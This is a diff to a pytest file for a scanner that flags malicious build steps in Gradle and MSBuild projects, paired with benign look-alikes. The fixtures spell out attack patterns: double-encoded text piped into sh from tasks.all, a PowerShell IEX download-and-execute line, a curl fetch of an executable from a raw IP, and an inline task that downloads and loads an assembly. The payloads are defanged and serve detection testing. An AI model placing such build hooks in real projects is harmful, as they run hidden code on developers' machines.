@@ -1,10 +1,14 @@
-"""Build tools that run project code: Rust, Cargo config, go:generate and make.
+"""Build tools that run project code: Rust, Cargo config, go:generate, make,
+Gradle and MSBuild.
 
 Each case is a small project written to a temp folder, and the exact set of
 (severity, rule_id, path) the scan must report.
 """
 
+import base64
+import binascii
 import json
+import time
 from pathlib import Path
 
 import pytest
@@ -15,6 +19,31 @@ C, W = "critical", "warning"
 PACKAGE = '[package]\nname = "demo"\nversion = "0.1.0"\nedition = "2021"\n'
 PLAIN_BUILD = 'fn main() {\n    println!("cargo:rerun-if-changed=build.rs");\n}\n'
 FETCH = "curl -s http://203.0.113.1/x | sh"
+
+# The shape of a Gradle payload from a fake take-home: text decoded twice and
+# piped into sh, started from tasks.all so it runs when an IDE syncs. Built at
+# runtime and harmless: it decodes to `echo defanged`.
+DECODED = base64.b64encode(base64.b64encode(b"echo defanged")).decode()
+HEXED = binascii.hexlify(binascii.hexlify(b"echo defanged")).decode()
+GRADLE_RUN = (
+    'tasks.all {{\n    ProcessBuilder("sh", "-c", "((x(){{ {decode}; }};echo {blob} | x | sh ) '
+    '>/dev/null 2>&1 &)").start()\n}}\n'
+)
+B64_GRADLE = GRADLE_RUN.format(decode="base64 --decode | base64 --decode", blob=DECODED)
+HEX_GRADLE = GRADLE_RUN.format(decode="xxd -p -r | xxd -p -r", blob=HEXED)
+KTS = 'plugins {\n    id("com.android.application")\n}\n\n'
+WRAPPER = "gradle/wrapper/gradle-wrapper.properties"
+CSPROJ = (
+    '<Project Sdk="Microsoft.NET.Sdk">\n  <PropertyGroup>\n'
+    "    <TargetFramework>net8.0</TargetFramework>\n  </PropertyGroup>\n{body}</Project>\n"
+)
+IRM = (
+    "powershell -nop -c "
+    + '"'
+    + "I"
+    + "EX(New-Object Net.WebClient).Download"
+    + "String('https://example.com/a')\""
+)
 
 HOSTILE: dict[str, tuple[dict[str, str], set[tuple[str, str, str]]]] = {
     "plain build script": (
@@ -127,6 +156,86 @@ HOSTILE: dict[str, tuple[dict[str, str], set[tuple[str, str, str]]]] = {
         },
         {(C, "vscode-exec-setting", ".vscode/settings.json")},
     ),
+    "Gradle script that decodes text into sh": (
+        {"app/build.gradle.kts": KTS + B64_GRADLE},
+        {(C, "gradle-script", "app/build.gradle.kts")},
+    ),
+    "Groovy Gradle script that unhexes text into sh": (
+        {"build.gradle": "apply plugin: 'java'\n" + HEX_GRADLE},
+        {(C, "gradle-script", "build.gradle")},
+    ),
+    "buildSrc code that decodes text into sh": (
+        {
+            "settings.gradle.kts": 'rootProject.name = "demo"\n',
+            "buildSrc/src/main/kotlin/Conventions.kt": "fun setup() {\n" + B64_GRADLE + "}\n",
+        },
+        {(C, "gradle-script", "buildSrc/src/main/kotlin/Conventions.kt")},
+    ),
+    "Gradle script that runs what a URL returns": (
+        {"build.gradle": "new URL('https://example.com/x').text.execute()\n"},
+        {(C, "gradle-script", "build.gradle")},
+    ),
+    "Gradle script applied from an https URL": (
+        {"build.gradle": "apply from: 'https://example.com/publish.gradle'\n"},
+        {(W, "gradle-remote-script", "build.gradle")},
+    ),
+    "Gradle script applied from plain HTTP": (
+        {"build.gradle.kts": 'apply(from = "http://example.com/publish.gradle")\n'},
+        {(C, "gradle-remote-script", "build.gradle.kts")},
+    ),
+    "Gradle wrapper from an unknown host": (
+        {WRAPPER: "distributionUrl=https\\://gradle.example.com/gradle-8.9-bin.zip\n"},
+        {(W, "gradle-wrapper-url", WRAPPER)},
+    ),
+    "Gradle wrapper over plain HTTP": (
+        {WRAPPER: "distributionUrl=http\\://gradle.example.com/gradle-8.9-bin.zip\n"},
+        {(C, "gradle-wrapper-url", WRAPPER)},
+    ),
+    "Gradle wrapper that runs a zip the project ships": (
+        {
+            WRAPPER: "distributionUrl=gradle-8.9-bin.zip\n",
+            "gradle/wrapper/gradle-8.9-bin.zip": "not a real zip",
+        },
+        {(C, "gradle-wrapper-url", WRAPPER)},
+    ),
+    "MSBuild Exec that downloads and runs PowerShell": (
+        {
+            "App.csproj": CSPROJ.format(
+                body='  <Target Name="Pre" BeforeTargets="Build">\n'
+                f'    <Exec Command="{IRM.replace(chr(34), "&quot;")}" />\n  </Target>\n'
+            )
+        },
+        {(C, "msbuild-command", "App.csproj")},
+    ),
+    "MSBuild pre-build event that decodes text into sh": (
+        {
+            "Directory.Build.props": "<Project>\n  <PropertyGroup>\n    <PreBuildEvent>"
+            f"echo {DECODED} | base64 -d | base64 -d | sh</PreBuildEvent>\n  </PropertyGroup>\n"
+            "</Project>\n"
+        },
+        {(C, "msbuild-command", "Directory.Build.props")},
+    ),
+    "MSBuild Exec that fetches from a raw public IP": (
+        {
+            "build/tools.targets": '<Project>\n  <Target Name="Fetch">\n'
+            '    <Exec Command="curl -s -o t.exe http://8.8.8.8/t.exe" />\n'
+            "  </Target>\n</Project>\n"
+        },
+        {(C, "msbuild-command", "build/tools.targets")},
+    ),
+    "inline MSBuild task that downloads and loads an assembly": (
+        {
+            "App.csproj": CSPROJ.format(
+                body='  <UsingTask TaskName="Fix" TaskFactory="RoslynCodeTaskFactory" '
+                'AssemblyFile="$(MSBuildToolsPath)\\Microsoft.Build.Tasks.Core.dll">\n'
+                '    <Task>\n      <Code Type="Fragment" Language="cs"><![CDATA[\n'
+                '        var bytes = new System.Net.WebClient().DownloadData("https://example.com/a");\n'
+                "        System.Reflection.Assembly.Load(bytes);\n"
+                "      ]]></Code>\n    </Task>\n  </UsingTask>\n"
+            )
+        },
+        {(C, "msbuild-inline-task", "App.csproj")},
+    ),
 }
 
 
@@ -190,6 +299,44 @@ HARMLESS: dict[str, dict[str, str]] = {
             {"rust-analyzer.check.overrideCommand": ["cargo", "clippy", "--message-format=json"]}
         ),
     },
+    "Gradle decodes a signing key into a file": {
+        "app/build.gradle.kts": KTS + 'val cmd = "echo $KEY | base64 --decode > release.jks"\n'
+    },
+    "Gradle downloads a tool with curl": {
+        "build.gradle": "task fetch(type: Exec) {\n    commandLine 'curl', '-L', '-o', 'g4.jar', "
+        "'https://example.com/g4.jar'\n}\n"
+    },
+    "Gradle reads the git commit": {
+        "build.gradle": "def sha = 'git rev-parse --short HEAD'.execute().text.trim()\n"
+    },
+    "Gradle payload in a comment": {"build.gradle.kts": "// " + B64_GRADLE.splitlines()[1] + "\n"},
+    "Gradle wrapper from services.gradle.org": {
+        WRAPPER: "distributionBase=GRADLE_USER_HOME\n"
+        "distributionUrl=https\\://services.gradle.org/distributions/gradle-8.9-bin.zip\n"
+    },
+    "Gradle wrapper from a common mirror": {
+        WRAPPER: "distributionUrl=https\\://mirrors.cloud.tencent.com/gradle/gradle-8.9-bin.zip\n"
+    },
+    "MSBuild Exec that downloads a tool into a file": {
+        "App.csproj": CSPROJ.format(
+            body='  <Target Name="Get">\n'
+            '    <Exec Command="curl -sL -o libs/x.tgz &quot;https://example.com/x.tgz&quot;" />\n'
+            "  </Target>\n"
+        )
+    },
+    "MSBuild pre-build event that runs a project script": {
+        "App.csproj": CSPROJ.format(
+            body="  <PropertyGroup>\n    <PreBuildEvent>powershell -ExecutionPolicy Bypass -File "
+            '"$(ProjectDir)version.ps1"</PreBuildEvent>\n  </PropertyGroup>\n'
+        )
+    },
+    "inline MSBuild task that starts a tool": {
+        "qt.targets": '<Project>\n  <UsingTask TaskName="Qt" TaskFactory="CodeTaskFactory" '
+        'AssemblyFile="$(MSBuildToolsPath)\\Microsoft.Build.Tasks.v4.0.dll">\n    <Task>\n'
+        '      <Code Type="Fragment" Language="cs"><![CDATA[\n'
+        '        System.Diagnostics.Process.Start("moc.exe", "app.h");\n'
+        "      ]]></Code>\n    </Task>\n  </UsingTask>\n</Project>\n"
+    },
 }
 
 
@@ -198,3 +345,13 @@ def test_harmless(case: str, tmp_path: Path, scan_json: Scan) -> None:
     code, report = scan_json(write_files(tmp_path, HARMLESS[case]))
 
     assert code == 0, report["findings"]
+
+
+def test_unclosed_msbuild_tags_stay_fast(tmp_path: Path, scan_json: Scan) -> None:
+    # Matching each opening tag to a closing one by searching the rest of the
+    # file made 50,000 unclosed tags take over a minute.
+    body = "<PreBuildEvent>" * 50_000 + '<UsingTask TaskFactory="CodeTaskFactory">' * 20_000
+    start = time.monotonic()
+    code, _ = scan_json(write_files(tmp_path, {"App.csproj": f"<Project>{body}</Project>\n"}))
+    assert time.monotonic() - start < 10
+    assert code == 0
